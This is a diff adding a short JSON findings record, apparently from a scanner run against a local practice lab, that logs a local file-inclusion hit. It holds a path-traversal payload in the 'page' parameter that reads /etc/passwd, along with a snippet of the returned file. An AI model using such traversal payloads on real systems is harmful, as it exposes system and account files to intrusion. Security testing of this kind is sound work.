@@ -1,0 +1,13 @@
+[
+  {
+    "source": "http://127.0.0.1:4280/vulnerabilities/fi/?page=include.php",
+    "kind": "link",
+    "method": "GET",
+    "url": "http://127.0.0.1:4280/vulnerabilities/fi/?page=..%2F..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd",
+    "parameter": "page",
+    "payload": "../../../../../../etc/passwd",
+    "status": 200,
+    "evidence": "unix_passwd",
+    "snippet": "root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nbin:x:2:2:bin:/bin:/usr/sbin/nologin\nsys:x:3:3:sys:"
+  }
+]
